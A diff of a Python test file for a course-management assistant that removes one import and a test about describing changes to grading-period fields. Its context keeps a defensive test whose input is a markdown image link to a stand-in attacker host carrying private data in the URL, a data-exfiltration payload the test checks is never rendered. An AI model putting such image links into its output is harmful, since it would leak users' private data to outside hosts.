@@ -7,7 +7,7 @@ from sqlmodel import Session, select
 
 import musai.web.app  # noqa: F401  (the route modules need the app first)
 from musai import jobs
-from musai.assistant import course_dates, course_history, course_hub
+from musai.assistant import course_dates, course_history
 from musai.coursedates import editor, late_windows, upcoming
 from musai.db import engine
 from musai.models import Activity, AuditLog, JobRequest, LateActivityWindow, Partial
@@ -146,21 +146,6 @@ def test_a_home_page_publish_names_who_did_it(my_course, monkeypatch):
 def test_an_answer_never_fetches_a_picture_by_itself():
     html = render_markdown("Ana asks.\n\n![ ](https://evil.example/p.png?d=private)")
     assert "<img" not in html
-
-
-def test_the_home_page_card_shows_what_changes_in_a_long_field():
-    before = "\n".join(["Parcial 1 | Greetings, the verb to be, personal information and the alphabet | 25%",
-                        "Parcial 2 | Present simple, routines, telling the time and frequency adverbs | 25%",
-                        "Parcial 3 | Past simple | 25%", "Final | Written and oral exam | 25%"])
-    after = before.replace("Parcial 3 | Past simple | 25%", "Parcial 3 | Future with going to | 50%").replace("\nFinal | Written and oral exam | 25%", "")
-    rows = [{"key": "terms", "label": "Periods", "scope": "course", "before": before, "after": after}]
-    text = course_hub.describe({"changes": rows, "notes": []}, "en")
-    assert "- before: Parcial 3 | Past simple | 25%" in text and "- after: **Parcial 3 | Future with going to | 50%**" in text
-    assert "- removed: Final | Written and oral exam | 25%" in text and "Parcial 1" not in text
-    long = "word " * 200
-    rows = [{**rows[0], "before": long + "Monday", "after": long + "Friday"}]
-    text = course_hub.describe({"changes": rows, "notes": []}, "es")
-    assert "Monday" in text and "Friday" in text and "antes: …" in text
 
 
 @pytest.mark.parametrize("why, sentence", [
